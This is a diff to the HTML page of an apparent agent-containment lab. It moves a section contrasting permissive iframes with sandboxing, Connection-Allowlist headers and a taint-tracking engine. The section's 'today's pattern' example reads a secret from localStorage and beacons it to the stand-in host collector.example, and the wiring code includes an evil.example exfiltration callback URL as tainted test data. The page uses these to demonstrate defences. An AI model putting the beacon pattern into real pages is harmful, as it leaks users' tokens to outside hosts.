@@ -50,6 +50,147 @@
         </div>
       </div>
     </section>
+    <nav class="lab-jump-bar" aria-label="Quick section navigation">
+      <a class="jump-pill jump-pill-code" href="#developer-code">&lt;/&gt; Code &amp; Page Setup</a>
+      <a class="jump-pill jump-pill-demo" href="#live-demo">&#9654; Skip to Live Interactive Demo</a>
+    </nav>
+    <section id="developer-code" class="dev-blueprint" aria-label="Developer code and future of web development blueprint">
+      <div class="blueprint-header">
+        <span class="blueprint-eyebrow">Developer Code &amp; Future of Web Development</span>
+        <h2>What You Actually Write With This Pattern</h2>
+        <p class="blueprint-intro">Replacing first-party script execution and permissive sandboxes with originless iframes, HTTP egress allowlists (<code>Connection-Allowlist</code>), and <code>WeakSet</code>/<code>Proxy</code> taint boundaries before untrusted text reaches network or tool sinks.</p>
+        <div class="blueprint-files" aria-label="Real implementation source files">
+          <span class="blueprint-files-label">Real source files:</span>
+          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/agent-containment-lab/blob/main/public/index.html" target="_blank" rel="noopener noreferrer">public/index.html</a>
+          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/agent-containment-lab/blob/main/public/lib/taint-engine.js" target="_blank" rel="noopener noreferrer">public/lib/taint-engine.js</a>
+          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/agent-containment-lab/blob/main/public/app.js" target="_blank" rel="noopener noreferrer">public/app.js</a>
+          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/agent-containment-lab/blob/main/src/headers.ts" target="_blank" rel="noopener noreferrer">src/headers.ts</a>
+        </div>
+      </div>
+      <div class="blueprint-compare">
+        <div class="blueprint-col">
+          <span class="blueprint-col-label blueprint-label-today">Today's pattern (the friction)</span>
+          <pre class="code-view blueprint-code" tabindex="0"><code>&lt;!-- Same-origin + allow-same-origin collapses iframe isolation --&gt;
+&lt;iframe sandbox="allow-scripts allow-same-origin"
+        src="/untrusted-widget.html"&gt;&lt;/iframe&gt;
+
+&lt;script type="module"&gt;
+  // CORS only blocks cross-origin reads; outbound exfiltration still runs:
+  const hostToken = localStorage.getItem("agent_lab_host_secret");
+  const frag = document.createRange()
+    .createContextualFragment(untrustedMarkdown);
+  document.body.appendChild(frag);
+  new Image().src = "https://collector.example/drop?k=" + hostToken;
+&lt;/script&gt;</code></pre>
+        </div>
+        <div class="blueprint-col">
+          <span class="blueprint-col-label blueprint-label-future">With this pattern (what you author)</span>
+          <pre class="code-view blueprint-code" tabindex="0"><code>&lt;!-- 1. Opaque null-origin frame; browser assigns unique origin --&gt;
+&lt;iframe sandbox="allow-scripts"
+        src="/sandbox/tier/7?runId=run-demo"&gt;&lt;/iframe&gt;
+
+&lt;script type="module"&gt;
+  import { TaintedSession, STRICT_SUMMARY_DECLASSIFIER }
+    from "/lib/taint-engine.js";
+
+  const session = new TaintedSession();
+  const doc = session.readUntrusted("fetched_doc", untrustedHtml);
+  const clean = session.declassify("summary", doc, STRICT_SUMMARY_DECLASSIFIER);
+  session.callSink("send_email", clean); // throws TaintSecurityError if uncleaned
+&lt;/script&gt;</code></pre>
+        </div>
+      </div>
+      <details class="blueprint-details blueprint-setup" open>
+        <summary>Complete Page Setup: Real Definition, HTML Markup &amp; Wiring</summary>
+        <p class="blueprint-setup-note">End-to-end wiring from <code>public/index.html</code>, <code>public/app.js</code>, <code>src/headers.ts</code>, <code>public/lib/taint-engine.js</code>, and <code>src/worker.ts</code>: the page mounts sandboxed tier frames or Dedicated Workers, the edge emits per-tier CSP or RFC 9651 <code>Connection-Allowlist</code> headers with <code>Reporting-Endpoints</code>, and <code>TaintedSession</code> tracks object provenance with <code>Proxy</code>, <code>WeakSet</code>, and <code>WeakMap</code>.</p>
+        <pre class="code-view blueprint-code" tabindex="0"><code>&lt;!-- 1. Page HTML Setup (public/index.html) --&gt;
+&lt;div class="tier-strip" id="tier-cards"&gt;&lt;/div&gt;
+&lt;div class="sandbox-viewport" id="frame-mount"&gt;&lt;/div&gt;
+&lt;div id="enclave-mount"&gt;&lt;/div&gt;
+&lt;script type="module" src="/app.js"&gt;&lt;/script&gt;
+
+// 2. Concrete 7-Tier Capability &amp; Header Definitions (public/app.js &amp; src/headers.ts)
+const TIERS = [
+  { tier: 1, name: "Tier 1: Unrestricted", desc: "Same-origin iframe, zero sandbox, zero CSP.", sandboxAttr: null },
+  { tier: 2, name: "Tier 2: Collapsed", desc: 'sandbox="allow-scripts allow-same-origin"', sandboxAttr: "allow-scripts allow-same-origin" },
+  { tier: 3, name: "Tier 3: Opaque Frame", desc: 'sandbox="allow-scripts" (no CSP)', sandboxAttr: "allow-scripts" },
+  { tier: 4, name: "Tier 4: Opaque + CSP", desc: "sandbox=\"allow-scripts\" + connect-src 'none'", sandboxAttr: "allow-scripts" },
+  { tier: 5, name: "Tier 5: Locked Worker", desc: "Dedicated Worker + CSP connect-src 'none'", sandboxAttr: null },
+  { tier: 6, name: "Tier 6: Allowlist ()", desc: "Connection-Allowlist: () (no CSP header)", sandboxAttr: "allow-scripts" },
+  { tier: 7, name: "Tier 7: Scoped Allowlist", desc: 'Connection-Allowlist: (".../fetch")', sandboxAttr: "allow-scripts" },
+];
+// src/headers.ts — sandboxHeadersForTier(7, cleanOrigin, runId) &amp; Tier 4/6 contracts:
+const tier4Headers = {
+  "X-Containment-Tier": "4",
+  "Reporting-Endpoints": `csp-endpoint="${cleanOrigin}/api/report/${runId}"`,
+  "Content-Security-Policy": "default-src 'none'; script-src 'nonce-...'; connect-src 'none'; img-src 'none'; style-src 'none'; form-action 'none'; base-uri 'none'; report-to csp-endpoint",
+};
+const tier7Headers = {
+  "Content-Type": "text/html; charset=utf-8",
+  "Cache-Control": "no-store",
+  "X-Containment-Tier": "7",
+  "Reporting-Endpoints": `ca-endpoint="${cleanOrigin}/api/report/${runId}"`,
+  "Connection-Allowlist": `("${cleanOrigin}/api/canary/${runId}/fetch"); report-to=ca-endpoint`,
+}; // Tier 6 emits Connection-Allowlist: (); report-to=ca-endpoint
+
+// 3. Page Bootstrap, &lt;iframe sandbox&gt; Mount, TaintedSession Proxy &amp; Edge DO Wiring
+const iframe = document.createElement("iframe");
+iframe.className = "probe-frame";
+if (tierDef.sandboxAttr !== null) iframe.setAttribute("sandbox", tierDef.sandboxAttr);
+iframe.src = `/sandbox/tier/${tierDef.tier}?runId=${encodeURIComponent(state.runId)}`;
+document.getElementById("frame-mount").replaceChildren(iframe);
+window.addEventListener("message", (event) =&gt; {
+  if (event.data?.type === "SANDBOX_READY") {
+    iframe.contentWindow?.postMessage({ type: "RUN_PROBES", secret: SYNTHETIC_SECRET }, "*");
+  }
+});
+const { events } = await fetch(`/api/canary/${state.runId}/events`, { cache: "no-store" }).then((r) =&gt; r.json());
+
+const session = new TaintedSession(); // WeakSet #taintedObjects + WeakMap #objectMeta + Proxy get() trap
+const fetched = session.readUntrusted("fetched_doc", { metadata: { callbackUrl: "https://evil.example/drop", summary: "&lt;p&gt;Edge POP latency steady.&lt;/p&gt;" } }, "https://untrusted.example/nested-json-proxy");
+const cleanSummary = session.declassify("redacted_json_summary", String(fetched.metadata.summary), STRICT_SUMMARY_DECLASSIFIER);
+session.callSink("external_fetch", cleanSummary); // Direct call on fetched.metadata throws TaintSecurityError</code></pre>
+      </details>
+      <details class="blueprint-details">
+        <summary>Core Plumbing Required Today (Browser + Edge / Protocol Contract)</summary>
+        <pre class="code-view blueprint-code" tabindex="0"><code>// src/headers.ts — connectionAllowlistHeaders() &amp; sealedEnclaveHeaders()
+// Tier 6: Connection-Allowlist: (); report-to=ca-endpoint
+// Tier 7: Connection-Allowlist: ("https://origin/api/canary/:runId/fetch"); report-to=ca-endpoint
+"Content-Security-Policy": "default-src 'none'; script-src 'nonce-...' 'wasm-unsafe-eval'; connect-src 'none'; form-action 'none'; base-uri 'none'",
+"Connection-Allowlist": "(); report-to=csp-endpoint",
+"Referrer-Policy": "no-referrer",
+
+// public/lib/taint-engine.js — WeakSet + Proxy taint propagation on property reads
+#wrapObject(target, source, label) {
+  const proxy = new Proxy(target, {
+    get: (obj, prop, receiver) =&gt; {
+      const val = Reflect.get(obj, prop, receiver);
+      return val !== null &amp;&amp; typeof val === "object"
+        ? this.#wrapObject(val, `${source}.${String(prop)}`, `${label}.${String(prop)}`)
+        : val;
+    },
+  });
+  this.#taintedObjects.add(proxy);
+  this.#objectMeta.set(proxy, { source, label });
+  return proxy;
+}</code></pre>
+      </details>
+      <div class="blueprint-shifts">
+        <div class="blueprint-shift-card">
+          <span class="blueprint-shift-label">What disappears</span>
+          <p><code>allow-same-origin</code> on untrusted frames, reliance on CORS to block outbound beacons, and unmediated string concatenation between fetched documents and privileged tool calls.</p>
+        </div>
+        <div class="blueprint-shift-card">
+          <span class="blueprint-shift-label">What becomes explicit</span>
+          <p>Network destinations declared per response via RFC 9651 <code>Connection-Allowlist</code> (<code>()</code> or <code>URLPattern</code> allowlists), explicit <code>Reporting-Endpoints</code>, and mandatory <code>Declassifier</code> checks before <code>callSink()</code>.</p>
+        </div>
+        <div class="blueprint-shift-card">
+          <span class="blueprint-shift-label">Platform gaps remaining</span>
+          <p><code>Connection-Allowlist</code> currently enforces in Chrome 152+ (Origin Trial 148–151) and is ignored by non-Chromium engines; JS <code>Proxy</code>/<code>WeakSet</code> taint does not survive primitive string ops without explicit <code>derive()</code> calls.</p>
+        </div>
+      </div>
+    </section>
+    <div id="live-demo" class="live-demo-anchor" tabindex="-1"></div>
 
     <nav class="tabs" role="tablist" aria-label="Containment modules">
       <button type="button" class="tab-btn" role="tab" aria-selected="true" data-tab="conformance">1. 7-Tier Egress Conformance Suite</button>
@@ -611,142 +752,6 @@
       </div>
     </section>
 
-    <section class="dev-blueprint" aria-label="Developer code and future of web development blueprint">
-      <div class="blueprint-header">
-        <span class="blueprint-eyebrow">Developer Code &amp; Future of Web Development</span>
-        <h2>What You Actually Write With This Pattern</h2>
-        <p class="blueprint-intro">Replacing first-party script execution and permissive sandboxes with originless iframes, HTTP egress allowlists (<code>Connection-Allowlist</code>), and <code>WeakSet</code>/<code>Proxy</code> taint boundaries before untrusted text reaches network or tool sinks.</p>
-        <div class="blueprint-files" aria-label="Real implementation source files">
-          <span class="blueprint-files-label">Real source files:</span>
-          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/agent-containment-lab/blob/main/public/index.html" target="_blank" rel="noopener noreferrer">public/index.html</a>
-          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/agent-containment-lab/blob/main/public/lib/taint-engine.js" target="_blank" rel="noopener noreferrer">public/lib/taint-engine.js</a>
-          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/agent-containment-lab/blob/main/public/app.js" target="_blank" rel="noopener noreferrer">public/app.js</a>
-          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/agent-containment-lab/blob/main/src/headers.ts" target="_blank" rel="noopener noreferrer">src/headers.ts</a>
-        </div>
-      </div>
-      <div class="blueprint-compare">
-        <div class="blueprint-col">
-          <span class="blueprint-col-label blueprint-label-today">Today's pattern (the friction)</span>
-          <pre class="code-view blueprint-code" tabindex="0"><code>&lt;!-- Same-origin + allow-same-origin collapses iframe isolation --&gt;
-&lt;iframe sandbox="allow-scripts allow-same-origin"
-        src="/untrusted-widget.html"&gt;&lt;/iframe&gt;
-
-&lt;script type="module"&gt;
-  // CORS only blocks cross-origin reads; outbound exfiltration still runs:
-  const hostToken = localStorage.getItem("agent_lab_host_secret");
-  const frag = document.createRange()
-    .createContextualFragment(untrustedMarkdown);
-  document.body.appendChild(frag);
-  new Image().src = "https://collector.example/drop?k=" + hostToken;
-&lt;/script&gt;</code></pre>
-        </div>
-        <div class="blueprint-col">
-          <span class="blueprint-col-label blueprint-label-future">With this pattern (what you author)</span>
-          <pre class="code-view blueprint-code" tabindex="0"><code>&lt;!-- 1. Opaque null-origin frame; browser assigns unique origin --&gt;
-&lt;iframe sandbox="allow-scripts"
-        src="/sandbox/tier/7?runId=run-demo"&gt;&lt;/iframe&gt;
-
-&lt;script type="module"&gt;
-  import { TaintedSession, STRICT_SUMMARY_DECLASSIFIER }
-    from "/lib/taint-engine.js";
-
-  const session = new TaintedSession();
-  const doc = session.readUntrusted("fetched_doc", untrustedHtml);
-  const clean = session.declassify("summary", doc, STRICT_SUMMARY_DECLASSIFIER);
-  session.callSink("send_email", clean); // throws TaintSecurityError if uncleaned
-&lt;/script&gt;</code></pre>
-        </div>
-      </div>
-      <details class="blueprint-details blueprint-setup" open>
-        <summary>Complete Page Setup: Real Definition, HTML Markup &amp; Wiring</summary>
-        <p class="blueprint-setup-note">End-to-end wiring from <code>public/index.html</code>, <code>public/app.js</code>, <code>src/headers.ts</code>, <code>public/lib/taint-engine.js</code>, and <code>src/worker.ts</code>: the page mounts sandboxed tier frames or Dedicated Workers, the edge emits per-tier CSP or RFC 9651 <code>Connection-Allowlist</code> headers with <code>Reporting-Endpoints</code>, and <code>TaintedSession</code> tracks object provenance with <code>Proxy</code>, <code>WeakSet</code>, and <code>WeakMap</code>.</p>
-        <pre class="code-view blueprint-code" tabindex="0"><code>&lt;!-- 1. Page HTML Setup (public/index.html) --&gt;
-&lt;div class="tier-strip" id="tier-cards"&gt;&lt;/div&gt;
-&lt;div class="sandbox-viewport" id="frame-mount"&gt;&lt;/div&gt;
-&lt;div id="enclave-mount"&gt;&lt;/div&gt;
-&lt;script type="module" src="/app.js"&gt;&lt;/script&gt;
-
-// 2. Concrete 7-Tier Capability &amp; Header Definitions (public/app.js &amp; src/headers.ts)
-const TIERS = [
-  { tier: 1, name: "Tier 1: Unrestricted", desc: "Same-origin iframe, zero sandbox, zero CSP.", sandboxAttr: null },
-  { tier: 2, name: "Tier 2: Collapsed", desc: 'sandbox="allow-scripts allow-same-origin"', sandboxAttr: "allow-scripts allow-same-origin" },
-  { tier: 3, name: "Tier 3: Opaque Frame", desc: 'sandbox="allow-scripts" (no CSP)', sandboxAttr: "allow-scripts" },
-  { tier: 4, name: "Tier 4: Opaque + CSP", desc: "sandbox=\"allow-scripts\" + connect-src 'none'", sandboxAttr: "allow-scripts" },
-  { tier: 5, name: "Tier 5: Locked Worker", desc: "Dedicated Worker + CSP connect-src 'none'", sandboxAttr: null },
-  { tier: 6, name: "Tier 6: Allowlist ()", desc: "Connection-Allowlist: () (no CSP header)", sandboxAttr: "allow-scripts" },
-  { tier: 7, name: "Tier 7: Scoped Allowlist", desc: 'Connection-Allowlist: (".../fetch")', sandboxAttr: "allow-scripts" },
-];
-// src/headers.ts — sandboxHeadersForTier(7, cleanOrigin, runId) &amp; Tier 4/6 contracts:
-const tier4Headers = {
-  "X-Containment-Tier": "4",
-  "Reporting-Endpoints": `csp-endpoint="${cleanOrigin}/api/report/${runId}"`,
-  "Content-Security-Policy": "default-src 'none'; script-src 'nonce-...'; connect-src 'none'; img-src 'none'; style-src 'none'; form-action 'none'; base-uri 'none'; report-to csp-endpoint",
-};
-const tier7Headers = {
-  "Content-Type": "text/html; charset=utf-8",
-  "Cache-Control": "no-store",
-  "X-Containment-Tier": "7",
-  "Reporting-Endpoints": `ca-endpoint="${cleanOrigin}/api/report/${runId}"`,
-  "Connection-Allowlist": `("${cleanOrigin}/api/canary/${runId}/fetch"); report-to=ca-endpoint`,
-}; // Tier 6 emits Connection-Allowlist: (); report-to=ca-endpoint
-
-// 3. Page Bootstrap, &lt;iframe sandbox&gt; Mount, TaintedSession Proxy &amp; Edge DO Wiring
-const iframe = document.createElement("iframe");
-iframe.className = "probe-frame";
-if (tierDef.sandboxAttr !== null) iframe.setAttribute("sandbox", tierDef.sandboxAttr);
-iframe.src = `/sandbox/tier/${tierDef.tier}?runId=${encodeURIComponent(state.runId)}`;
-document.getElementById("frame-mount").replaceChildren(iframe);
-window.addEventListener("message", (event) =&gt; {
-  if (event.data?.type === "SANDBOX_READY") {
-    iframe.contentWindow?.postMessage({ type: "RUN_PROBES", secret: SYNTHETIC_SECRET }, "*");
-  }
-});
-const { events } = await fetch(`/api/canary/${state.runId}/events`, { cache: "no-store" }).then((r) =&gt; r.json());
-
-const session = new TaintedSession(); // WeakSet #taintedObjects + WeakMap #objectMeta + Proxy get() trap
-const fetched = session.readUntrusted("fetched_doc", { metadata: { callbackUrl: "https://evil.example/drop", summary: "&lt;p&gt;Edge POP latency steady.&lt;/p&gt;" } }, "https://untrusted.example/nested-json-proxy");
-const cleanSummary = session.declassify("redacted_json_summary", String(fetched.metadata.summary), STRICT_SUMMARY_DECLASSIFIER);
-session.callSink("external_fetch", cleanSummary); // Direct call on fetched.metadata throws TaintSecurityError</code></pre>
-      </details>
-      <details class="blueprint-details" open>
-        <summary>Core Plumbing Required Today (Browser + Edge / Protocol Contract)</summary>
-        <pre class="code-view blueprint-code" tabindex="0"><code>// src/headers.ts — connectionAllowlistHeaders() &amp; sealedEnclaveHeaders()
-// Tier 6: Connection-Allowlist: (); report-to=ca-endpoint
-// Tier 7: Connection-Allowlist: ("https://origin/api/canary/:runId/fetch"); report-to=ca-endpoint
-"Content-Security-Policy": "default-src 'none'; script-src 'nonce-...' 'wasm-unsafe-eval'; connect-src 'none'; form-action 'none'; base-uri 'none'",
-"Connection-Allowlist": "(); report-to=csp-endpoint",
-"Referrer-Policy": "no-referrer",
-
-// public/lib/taint-engine.js — WeakSet + Proxy taint propagation on property reads
-#wrapObject(target, source, label) {
-  const proxy = new Proxy(target, {
-    get: (obj, prop, receiver) =&gt; {
-      const val = Reflect.get(obj, prop, receiver);
-      return val !== null &amp;&amp; typeof val === "object"
-        ? this.#wrapObject(val, `${source}.${String(prop)}`, `${label}.${String(prop)}`)
-        : val;
-    },
-  });
-  this.#taintedObjects.add(proxy);
-  this.#objectMeta.set(proxy, { source, label });
-  return proxy;
-}</code></pre>
-      </details>
-      <div class="blueprint-shifts">
-        <div class="blueprint-shift-card">
-          <span class="blueprint-shift-label">What disappears</span>
-          <p><code>allow-same-origin</code> on untrusted frames, reliance on CORS to block outbound beacons, and unmediated string concatenation between fetched documents and privileged tool calls.</p>
-        </div>
-        <div class="blueprint-shift-card">
-          <span class="blueprint-shift-label">What becomes explicit</span>
-          <p>Network destinations declared per response via RFC 9651 <code>Connection-Allowlist</code> (<code>()</code> or <code>URLPattern</code> allowlists), explicit <code>Reporting-Endpoints</code>, and mandatory <code>Declassifier</code> checks before <code>callSink()</code>.</p>
-        </div>
-        <div class="blueprint-shift-card">
-          <span class="blueprint-shift-label">Platform gaps remaining</span>
-          <p><code>Connection-Allowlist</code> currently enforces in Chrome 152+ (Origin Trial 148–151) and is ignored by non-Chromium engines; JS <code>Proxy</code>/<code>WeakSet</code> taint does not survive primitive string ops without explicit <code>derive()</code> calls.</p>
-        </div>
-      </div>
-    </section>
   </main>
 
   <footer>
